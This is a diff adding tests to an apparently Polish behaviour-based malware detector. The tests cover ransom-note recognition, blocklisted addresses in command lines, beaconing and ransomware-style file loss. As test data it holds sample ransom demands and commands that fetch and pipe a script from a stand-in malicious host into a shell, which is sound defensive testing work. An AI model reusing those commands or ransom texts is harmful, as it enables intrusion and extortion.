@@ -15,6 +15,7 @@ from aegis.models import (
     SCORE_INTEL_NETWORK,
     BehaviorEvent,
     BehaviorKind,
+    Detection,
     DetectionLayer,
     Indicator,
     IndicatorKind,
@@ -435,6 +436,44 @@ def test_ransom_note_language_fires_on_a_single_file(config):
     assert fired[0].score == SCORE_BEHAVIOR_STRONG
 
 
+def written(engine: BehaviorEngine, text: str) -> set[str]:
+    engine.observe(
+        BehaviorEvent(kind=BehaviorKind.FILE_CREATE, timestamp=8_050.0, path="/home/u/strona.html",
+                      pid=19, process="przegladarka", size=len(text), entropy=4.6,
+                      extra={"sample_text": text})
+    )
+    return rules_fired(engine, 19)
+
+
+@pytest.mark.parametrize("text", [
+    "Twoje pliki zostały zaszyfrowane silnym algorytmem. Odszyfrowanie jest możliwe po wpłacie "
+    "0,1 bitcoin. Pobierz Tor Browser i wejdź na nasz adres .onion.",
+    "Zapłać okup, inaczej nikt nie odzyska danych. Tylko my mamy klucz prywatny. Bitcoin, Monero.",
+    "All of your files are encrypted. Decrypting of your files is only possible with the private "
+    "key on our secret server. Install Tor Browser and open example.onion",
+    "Your files are encrypted, and currently unavailable. Just we have the private key. "
+    "Download TOR browser and open our website: example.onion",
+    "If you want to decrypt your files you need to pay. We accept Bitcoin and Monero. Contact us.",
+], ids=["pl", "pl-okup", "tylko-my", "niedostepne", "zaplac"])
+def test_demands_are_recognised_by_what_they_say(config, text):
+    assert NOTE in written(BehaviorEngine(config), text)
+
+
+@pytest.mark.parametrize("text", [
+    "Jak korzystać z Tor Browser. Tor Browser łączy się z adresami .onion. Darowizny przyjmujemy "
+    "w Bitcoin i Monero. Klucz prywatny (private key) portfela trzymaj offline. Contact us",
+    "Darowizny: Bitcoin, Monero lub przelew. Kopia strony w sieci onion. Contact us.",
+    "Your files are encrypted on your device. Only you can decrypt your files, because only you "
+    "have the decryption key, a private key. We accept Bitcoin. Tor Browser users: example.onion",
+    "Twoje pliki są zaszyfrowane, zanim opuszczą komputer. Klucz prywatny masz tylko Ty. "
+    "Odszyfrowanie bez hasła jest niemożliwe. Płacisz kartą albo w Bitcoin i Monero.",
+    "Okupacja Warszawy. Okupant zajął miasto. Bitcoin, Monero, onion i private key to nowe słowa.",
+], ids=["tor", "stopka", "chmura", "chmura-pl", "okupacja"])
+def test_a_page_about_the_same_things_demands_nothing(config, text):
+    """The words of the trade are not enough: nobody says that anything has happened."""
+    assert NOTE not in written(BehaviorEngine(config), text)
+
+
 def test_ransom_note_strong_name_shapes_need_two_directories(config):
     engine = BehaviorEngine(config)
     t = 8_100.0
@@ -509,6 +548,128 @@ def test_blocklisted_connection_matches_domains_by_host(config):
     assert db.calls[0]["host"] == "evil.example"
 
 
+@pytest.fixture()
+def listed_places():
+    from aegis.core.signatures import SignatureDB
+
+    with SignatureDB(None) as db:
+        for kind, value in (
+            ("url", "http://zly.example.net/bin/x.sh"), ("domain", "zla-domena.example"),
+            ("ipv4", "93.184.216.34"),
+        ):
+            db.add(Indicator(kind=IndicatorKind(kind), value=value, name="URLhaus.Zly", source="u"))
+        yield db
+
+
+def started(command: str, exe: str = "/usr/bin/curl", *, pid: int = 77) -> BehaviorEvent:
+    return BehaviorEvent(
+        kind=BehaviorKind.PROCESS_START, timestamp=9_350.0, pid=pid, path=exe,
+        process=exe.rsplit("/", 1)[-1], cmdline=command, extra={"exe": exe},
+    )
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "curl -s http://zly.example.net/bin/x.sh", "sh -c wget -qO- HTTP://Zly.Example.net:80/bin/x.sh|sh",
+        "wget https://cdn.zla-domena.example/inny/plik", "python3 -c urlopen('http://93.184.216.34:8080/a')",
+    ],
+)
+def test_a_command_with_a_listed_address_counts_like_a_connection(config, bus, listed_places, command):
+    """Connections are only seen by number, so what a list says about names and pages
+    never matched anything."""
+    engine = BehaviorEngine(config, bus, listed_places)
+    fired = engine.observe(started(command))
+    assert [d.rule for d in fired] == [BLOCKLIST]
+    assert fired[0].layer is DetectionLayer.INTEL and fired[0].threat_name == "URLhaus.Zly"
+    assert "://" in fired[0].detail and fired[0].score == SCORE_INTEL_NETWORK
+    # Worth telling, but nothing to stop a program for.
+    assert engine.verdict_for(77).severity is Severity.MEDIUM
+    assert "z listy zagrożeń" in bus.history(types={EventType.BEHAVIOR_ALERT})[-1].message
+
+
+@pytest.mark.parametrize(
+    "command, exe",
+    [
+        ("gedit /home/u/lista-adresow.txt", "/usr/bin/gedit"), ("firefox https://example.com/", "/usr/lib/firefox/firefox"),
+        ("grep -r http://zly.example.net/bin/x.sh /var/log", "/usr/bin/grep"),
+        ("vim +/http://zly.example.net/bin/x.sh lista.txt", "/usr/bin/vim"),
+        ("curl http://zly.example.net/", "/usr/bin/curl"), ("curl https://example.com/zla-domena.example", "/usr/bin/curl"),
+        ("ping zla-domena.example", "/usr/bin/ping"),
+    ],
+)
+def test_commands_that_only_look_or_mean_something_else(config, listed_places, command, exe):
+    engine = BehaviorEngine(config, None, listed_places)
+    assert engine.observe(started(command, exe)) == []
+
+
+def test_calling_oneself_grep_is_no_excuse(config, listed_places):
+    engine = BehaviorEngine(config, None, listed_places)
+    fired = engine.observe(started("grep http://zly.example.net/bin/x.sh", "/tmp/.x/grep"))
+    assert BLOCKLIST in {d.rule for d in fired}
+
+
+@pytest.mark.parametrize("connected_first", [False, True])
+def test_an_address_in_a_command_and_the_connection_to_it_are_one_finding(
+    config, listed_places, connected_first
+):
+    """Somebody clicked on a bad link.  Counted twice, that would suspend the browser.
+    Whether the name and the number belong together is unknown to us, and connections
+    are looked at more often than the list of processes."""
+    events = [
+        started("firefox http://zly.example.net/bin/x.sh http://zla-domena.example/", "/usr/lib/firefox/firefox"),
+        BehaviorEvent(kind=BehaviorKind.NET_CONNECT, timestamp=9_351.0, pid=77,
+                      remote_host="93.184.216.34", remote_port=8080),
+    ]
+    engine = BehaviorEngine(config, None, listed_places)
+    for event in reversed(events) if connected_first else events:
+        event.timestamp = 9_350.0
+        engine.observe(event)
+    verdict = engine.verdict_for(77)
+    assert [(d.rule, d.indicator.value) for d in verdict.detections] == [(BLOCKLIST, "93.184.216.34")]
+    assert verdict.severity is Severity.MEDIUM
+
+
+def test_one_bad_page_says_less_about_the_rest_of_the_site(config, listed_places):
+    """Enough for a warning, but not to stop "git", in which the scanner always finds
+    some little thing."""
+    from aegis.engine.verdict import fuse
+
+    listed_places.add(Indicator(kind=IndicatorKind.DOMAIN, value="szkola.example", name="URLhaus.X",
+                                source="u", tags=("malware-url", "derived-from-url")))
+    little = Detection(layer=DetectionLayer.HEURISTIC, rule="suspicious_api_strings",
+                       threat_name="Heur.X", score=12.0, confidence=0.5)
+
+    def judged(command: str) -> list[Detection]:
+        engine = BehaviorEngine(config, None, listed_places)
+        engine.observe(started(command, "/usr/bin/git"))
+        assert engine.verdict_for(77).severity is Severity.MEDIUM
+        return engine.verdict_for(77).detections
+
+    site = judged("git clone https://szkola.example/projekt.git")
+    page = judged("git clone http://zly.example.net/bin/x.sh")
+    assert fuse([*site, little])[1] is Severity.MEDIUM
+    assert fuse([*page, little])[1] is Severity.HIGH
+
+
+def test_two_listed_connections_still_weigh_more_than_one(config, listed_places):
+    listed_places.add(Indicator(kind=IndicatorKind.IPV4, value="93.184.216.35", name="C2", source="u"))
+    engine = BehaviorEngine(config, None, listed_places)
+    engine.observe(started("/home/u/bot http://zly.example.net/bin/x.sh", "/home/u/bot"))
+    for host in ("93.184.216.34", "93.184.216.35"):
+        engine.observe(BehaviorEvent(kind=BehaviorKind.NET_CONNECT, timestamp=9_351.0, pid=77,
+                                     remote_host=host, remote_port=443))
+    assert engine.verdict_for(77).severity is Severity.HIGH
+
+
+def test_file_changes_do_not_repeat_what_the_command_said(config, listed_places):
+    """They carry the command line of whoever made them."""
+    engine = BehaviorEngine(config, None, listed_places)
+    event = started("curl -O http://zly.example.net/bin/x.sh")
+    event.kind, event.path = BehaviorKind.FILE_CREATE, "/home/u/x.sh"
+    assert engine.observe(event) == []
+
+
 def test_failing_intel_lookup_does_not_break_monitoring(config):
     db = FakeSignatureDB()
     db.raise_on_lookup = True
@@ -517,6 +678,7 @@ def test_failing_intel_lookup_does_not_break_monitoring(config):
         BehaviorEvent(kind=BehaviorKind.NET_CONNECT, timestamp=9_400.0, pid=24,
                       remote_host="1.2.3.4", remote_port=53)
     ) == []
+    assert engine.observe(started("curl http://1.2.3.4/x")) == []
 
 
 def test_beacon_pattern_needs_regular_intervals(config):
@@ -869,6 +1031,80 @@ def test_devices_at_home_are_not_command_servers(config, host, suspicious):
     assert (BEACON in rules_fired(engine, 75)) is suspicious
 
 
+@pytest.mark.parametrize("every", [5, 10, 14])
+def test_asking_many_servers_is_not_more_suspicious_than_asking_one(config, bus, every):
+    """Is the server up?  A home-made monitor asks a dozen of them all day long.
+
+    Each server used to count as another piece of evidence.
+    """
+    engine = BehaviorEngine(config, bus)
+    for turn in range(20):
+        for server in range(12):
+            engine.observe(
+                BehaviorEvent(kind=BehaviorKind.NET_CONNECT, pid=80, process="dostepnosc",
+                              timestamp=1e6 + turn * every + server * 0.05,
+                              remote_host=f"198.51.100.{server}", remote_port=443)
+            )
+    verdict = engine.verdict_for(80)
+    assert [d.rule for d in verdict.detections] == [BEACON]
+    assert verdict.severity is Severity.CLEAN, verdict.score
+    assert len(bus.history(types={EventType.BEHAVIOR_ALERT})) <= 1 + 20 * every // 120
+
+
+def restored_backup(engine: BehaviorEngine, pid: int = 81) -> None:
+    """The home folder of somebody who writes programs."""
+    files = [".bashrc", ".profile"]
+    for project in ("czujnik", "bramka", "sklep", "biblioteka"):
+        files += [f"{project}/gradlew.bat", *(f"{project}/Klasa{n}.java" for n in range(12))]
+    for number, name in enumerate(files):
+        engine.observe(
+            BehaviorEvent(kind=BehaviorKind.FILE_CREATE, timestamp=1e6 + number * 0.02, pid=pid,
+                          process="kopia", path=f"/home/u/odtworzone/{name}", size=900, entropy=4.8,
+                          extra={"content_hash": name.rpartition("/")[2] * 9})
+        )
+
+
+def test_weak_hints_do_not_vouch_for_each_other(config):
+    engine = BehaviorEngine(config)
+    restored_backup(engine)
+    verdict = engine.verdict_for(81)
+    assert {d.rule for d in verdict.detections} == {AUTOSTART, PROPAGATION, MASS_MODIFY}
+    assert not severity_at_least(verdict.severity, Severity.HIGH), verdict.score
+    bulk = next(d for d in verdict.detections if d.rule == MASS_MODIFY)
+    assert bulk.confidence < 0.6, "nic przekonującego za tym nie stoi"
+
+
+def test_a_convincing_reason_still_raises_the_weak_ones(config):
+    engine = BehaviorEngine(config)
+    restored_backup(engine)
+    for number in range(4):
+        engine.observe(
+            BehaviorEvent(kind=BehaviorKind.FILE_MODIFY, timestamp=1e6 + 3 + number, pid=81,
+                          process="kopia", path=f"/home/u/umowa{number}.docx", size=5000,
+                          entropy=7.95, extra={"fits_name": False})
+        )
+    assert severity_at_least(engine.verdict_for(81).severity, Severity.HIGH)
+
+
+def test_many_readme_files_and_one_odd_name_prove_nothing(config):
+    """The sources of some program, unpacked."""
+    engine = BehaviorEngine(config)
+    now = 1e6
+    for number in range(40):
+        engine.observe(
+            BehaviorEvent(kind=BehaviorKind.FILE_CREATE, timestamp=now + number * 0.02, pid=82,
+                          process="pobieracz", path=f"/z/pakiet{number}/README.txt", size=400,
+                          entropy=4.4)
+        )
+    engine.observe(
+        BehaviorEvent(kind=BehaviorKind.FILE_RENAME, timestamp=now + 1, pid=82, process="pobieracz",
+                      old_path="/z/a.txt", path="/z/a.txt.stare", size=400, entropy=4.4)
+    )
+    verdict = engine.verdict_for(82)
+    assert max(d.confidence for d in verdict.detections) < 0.6
+    assert verdict.severity is Severity.LOW
+
+
 def test_counts_are_in_proper_polish():
     from aegis.engine.verdict import count_pl
 
@@ -877,3 +1113,169 @@ def test_counts_are_in_proper_polish():
         "0 plików", "1 plik", "2 pliki", "4 pliki", "5 plików", "12 plików", "14 plików",
         "21 plików", "22 pliki", "112 plików", "124 pliki",
     ]
+
+
+@pytest.mark.parametrize("copies_first", [True, False], ids=["kopia-potem-kasowanie", "odwrotnie"])
+def test_it_does_not_matter_who_deleted_the_originals(config, bus, copies_first):
+    """Without the watchdog package, renaming looks like a new file and a deletion that
+    nobody can be found to have made.  The two were never put together."""
+    engine = BehaviorEngine(config, bus)
+    now = 1e6
+
+    def copy(number: int) -> None:
+        engine.observe(
+            BehaviorEvent(
+                kind=BehaviorKind.FILE_CREATE, timestamp=now, path=f"/d/umowa{number}.pdf.locked",
+                pid=76, process="zly", size=5000, entropy=7.95,
+                extra={"fits_name": False, "recognised": False},
+            )
+        )
+
+    def delete(number: int) -> None:
+        engine.observe(
+            BehaviorEvent(kind=BehaviorKind.FILE_DELETE, timestamp=now, path=f"/d/umowa{number}.pdf")
+        )
+
+    for step in (copy, delete) if copies_first else (delete, copy):
+        for number in range(12):
+            step(number)
+            now += 0.01
+    assert {ENCRYPT, RENAME_EXT} <= rules_fired(engine, 76)
+    assert len(engine.lost_files(76)) == 12
+    assert severity_at_least(engine.verdict_for(76).severity, Severity.HIGH)
+    assert ENCRYPT not in rules_fired(engine, None)
+    assert any(event.payload.get("pid") == 76 for event in bus.history())
+
+
+def test_deleting_other_files_does_not_make_a_copy_suspicious(config):
+    """Somebody encrypts a copy of a few files, somebody else empties a folder."""
+    engine = BehaviorEngine(config)
+    for number in range(12):
+        engine.observe(
+            BehaviorEvent(
+                kind=BehaviorKind.FILE_CREATE, timestamp=1e6 + number, pid=77, process="gpg2",
+                path=f"/d/umowa{number}.pdf.tajne", size=5000, entropy=7.95,
+                extra={"fits_name": False, "recognised": False},
+            )
+        )
+        engine.observe(
+            BehaviorEvent(
+                kind=BehaviorKind.FILE_DELETE, timestamp=1e6 + number, path=f"/d/stare{number}.pdf"
+            )
+        )
+    assert ENCRYPT not in rules_fired(engine, 77)
+
+
+# --------------------------------------------------------------------------
+# What only looks like an attack
+# --------------------------------------------------------------------------
+def changed(engine: BehaviorEngine, kind: str, path: str, when: float, pid=None, **extra) -> None:
+    """One file change with *noise* or something *sound* in it, as the watcher reports it."""
+    noise = extra.get("noise", False)
+    engine.observe(
+        BehaviorEvent(
+            kind=BehaviorKind(f"file_{kind}"), timestamp=when, path=path, pid=pid,
+            process="program" if pid else None, size=5000, entropy=7.95 if noise else 4.5,
+            old_path=extra.pop("old_path", None),
+            extra={"noise": noise, "sound": not noise, "fits_name": None if noise else True,
+                   "recognised": not noise, **extra},
+        )
+    )
+
+
+def alarm(engine: BehaviorEngine, pid=None) -> bool:
+    return bool({ENCRYPT, RENAME_EXT} & rules_fired(engine, pid))
+
+
+@pytest.mark.parametrize("copies_first", [True, False])
+def test_the_copy_is_deleted_as_well(config, copies_first):
+    """``app.js.br`` next to ``app.js`` is no longer all that is left of it."""
+    engine = BehaviorEngine(config)
+    for number in range(12):
+        changed(engine, "create", f"/d/m{number}.js.br", 1e6 + number, noise=True, copy=True)
+    names = [f"/d/m{number}.js" for number in range(12)]
+    doomed = [name + ".br" for name in names] + names if copies_first else names
+    for number, name in enumerate(doomed):
+        changed(engine, "delete", name, 1e6 + 60 + number / 100)
+    assert alarm(engine) is not copies_first
+    for number, name in enumerate(names):
+        changed(engine, "delete", name + ".br", 1e6 + 61 + number / 100)
+    assert engine.lost_files(None) == [] and not alarm(engine), "alarm zostaje odwołany"
+
+
+def test_a_copy_under_a_new_name_is_the_same_copy(config):
+    engine = BehaviorEngine(config)
+    for number in range(12):
+        name = f"/d/umowa{number}.docx"
+        changed(engine, "create", name + ".tmp", 1e6 + number, 83, noise=True, copy=True)
+        changed(engine, "rename", f"/d/{number}.zzz", 1e6 + 30 + number, noise=True, new=True,
+                old_path=name + ".tmp")
+        changed(engine, "delete", name, 1e6 + 60 + number)
+    assert len(engine.lost_files(83)) == 12, "liczy się ten, kto ją zapisał"
+
+
+def test_noise_makes_up_only_for_what_disappears_later(config):
+    """A folder is cleared, and then encrypted backups are put into it."""
+    for noise_first in (True, False):
+        engine = BehaviorEngine(config)
+        steps = [("create", "/d/{}.bak9"), ("delete", "/d/umowa{}.docx")]
+        for turn, (kind, path) in enumerate(steps if noise_first else steps[::-1]):
+            for number in range(12):
+                changed(engine, kind, path.format(number), 1e6 + turn * 5 + number / 10, 84,
+                        **({"noise": True, "copy": False} if kind == "create" else {}))
+        assert alarm(engine, 84) is noise_first
+        assert len(engine.lost_files(84)) == (12 if noise_first else 0)
+
+
+@pytest.mark.parametrize("writer", [85, None], ids=["wiadomo-kto", "nie-wiadomo-kto"])
+def test_the_old_version_put_aside_is_not_a_new_type(config, writer):
+    """exiftool keeps ``zdjecie.jpg_original`` and writes ``zdjecie.jpg`` anew.  It is often
+    clear who did one half of that, but not who did the other."""
+    engine = BehaviorEngine(config)
+    for number in range(40):
+        name, now = f"/z/IMG_{number}.jpg", 1e6 + number * 0.1
+        changed(engine, "rename", name + "_original", now, 85, old_path=name)
+        changed(engine, "rename", name, now + 0.01, writer, old_path=name + "_exiftool_tmp")
+    assert rules_fired(engine, 85) == {MASS_MODIFY}
+    # Without the new version it is what it looks like.
+    engine = BehaviorEngine(config)
+    for number in range(40):
+        name = f"/z/IMG_{number}.jpg"
+        changed(engine, "rename", name + "_original", 1e6 + number * 0.1, 85, old_path=name)
+    assert RENAME_EXT in rules_fired(engine, 85)
+
+
+@pytest.mark.parametrize("extension", [".nef", ".kra", ".webm"])
+def test_a_type_that_is_known_is_not_an_odd_name(config, extension):
+    engine = BehaviorEngine(config)
+    for number in range(30):
+        changed(engine, "rename", f"/z/Wakacje {number}{extension}", 1e6 + number, 86,
+                old_path=f"/z/IMG_{number}.jpg")
+    assert RENAME_EXT not in rules_fired(engine, 86)
+
+
+def test_repairing_the_damage_does_not_clear_who_did_it(config):
+    engine = BehaviorEngine(config)
+    for number in range(12):
+        changed(engine, "modify", f"/d/umowa{number}.docx", 1e6 + number, 87, noise=True,
+                fits_name=False)
+    for number in range(12):
+        changed(engine, "modify", f"/d/umowa{number}.docx", 1e6 + 20 + number, 88)
+    assert alarm(engine, 87) and not alarm(engine, 88)
+    # Whoever puts it right himself was only half-way through with writing it.
+    for number in range(12):
+        changed(engine, "modify", f"/d/umowa{number}.docx", 1e6 + 40 + number, 87)
+    assert not alarm(engine, 87)
+
+
+def test_a_document_is_lost_only_once(config):
+    """Copied, overwritten and deleted, as a thorough attack would do."""
+    engine = BehaviorEngine(config)
+    for number in range(12):
+        name, now = f"/d/umowa{number}.docx", 1e6 + number
+        changed(engine, "create", name + ".wncry", now, 89, noise=True, copy=True)
+        changed(engine, "modify", name, now + 0.1, 89, noise=True, wiped=True, fits_name=False)
+        changed(engine, "delete", name, now + 0.2, 89)
+    assert len(engine.lost_files(89)) == 12
+    detail = next(d.detail for d in engine.verdict_for(89).detections if d.rule == ENCRYPT)
+    assert detail == "12 dokumentów wymazanych"
